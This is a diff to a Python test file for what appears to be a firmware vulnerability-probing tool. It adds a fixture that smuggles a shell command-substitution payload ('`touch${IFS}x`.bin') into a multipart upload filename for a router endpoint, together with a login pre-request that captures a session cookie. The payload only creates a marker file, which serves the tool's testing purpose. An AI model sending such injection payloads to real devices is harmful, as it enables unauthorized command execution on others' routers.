@@ -12,6 +12,7 @@ from mango.tools.firmware_agent import (
     auth_from_adapter,
     classify_dynamic,
     detect_web_binary,
+    function_lookup_name,
     load_cve_references,
     validate_cve_mapping,
     validate_probe,
@@ -77,6 +78,39 @@ JNAP_PROBE = {
     'expected': 'marker',
     'confidence': 'medium',
     'reason': 'test JNAP probe',
+}
+
+MULTIPART_PROBE = {
+    'mode': 'multipart',
+    'method': 'POST',
+    'path': '/flupl/restore',
+    'content_type': 'multipart/form-data; boundary=----m60boundary',
+    'body_template': (
+        '------m60boundary\r\n'
+        'Content-Disposition: form-data; name="module"; filename="{payload}"\r\n'
+        'Content-Type: application/octet-stream\r\n\r\nABC\r\n'
+        '------m60boundary--\r\n'
+    ),
+    'payload_kind': 'command_substitution',
+    'payload': '`touch${IFS}x`.bin',
+    'control_body': (
+        '------m60boundary\r\n'
+        'Content-Disposition: form-data; name="module"; filename="safe.bin"\r\n'
+        'Content-Type: application/octet-stream\r\n\r\nABC\r\n'
+        '------m60boundary--\r\n'
+    ),
+    'markers': ['/tmp/www3/x'],
+    'expected': 'marker',
+    'confidence': 'high',
+    'reason': 'flupl restore filename reachability with uid login cookie',
+    'pre_requests': [{
+        'method': 'POST',
+        'path': '/DHMAPI/',
+        'headers': {'Content-Type': 'text/xml; charset=UTF-8', 'API-Action': 'Login'},
+        'body': '<Login><Action>request</Action></Login>',
+        'cookie_name': 'uid',
+        'cookie_from_body': '<Cookie>([^<]+)</Cookie>',
+    }],
 }
 
 
@@ -185,6 +219,21 @@ class TestProbeValidation(unittest.TestCase):
                            JNAP_MAPPING)
         with self.assertRaises(ValueError):
             validate_probe(dict(JNAP_PROBE, path='/other'), JNAP_MAPPING)
+
+    def test_multipart_probe_and_pre_request(self):
+        probe = validate_probe(MULTIPART_PROBE, MAPPING)
+        self.assertEqual(probe['mode'], 'multipart')
+        self.assertIn('filename="`touch${IFS}x`.bin"', probe['trigger_body'])
+        self.assertEqual(probe['pre_requests'][0]['cookie_name'], 'uid')
+        self.assertEqual(probe['pre_requests'][0]['cookie_from_body'],
+                         '<Cookie>([^<]+)</Cookie>')
+        self.assertNotIn('{payload}', probe['control_body'])
+        with self.assertRaises(ValueError):
+            validate_probe(dict(MULTIPART_PROBE, content_type='application/json'), MAPPING)
+        with self.assertRaises(ValueError):
+            validate_probe(dict(MULTIPART_PROBE, pre_requests=[{
+                'method': 'POST', 'path': '/DHMAPI/', 'cookie_name': 'uid',
+                'cookie_from_body': '('}]), MAPPING)
 
 
 class TestDynamicClassification(unittest.TestCase):
@@ -376,6 +425,12 @@ class TestNvdReferenceFallback(unittest.TestCase):
 
 
 class TestBinaryAndAdapterHelpers(unittest.TestCase):
+    def test_function_lookup_name_extracts_ida_symbol(self):
+        self.assertEqual(
+            function_lookup_name('flupl Module Upload Handler (sub_34C90 in /usr/bin/httpd)'),
+            'sub_34C90')
+        self.assertEqual(function_lookup_name('formWlSiteSurvey'), 'formWlSiteSurvey')
+
     def test_detect_web_binary_prefers_known_name_and_accepts_requested(self):
         with tempfile.TemporaryDirectory() as temp:
             root = Path(temp)
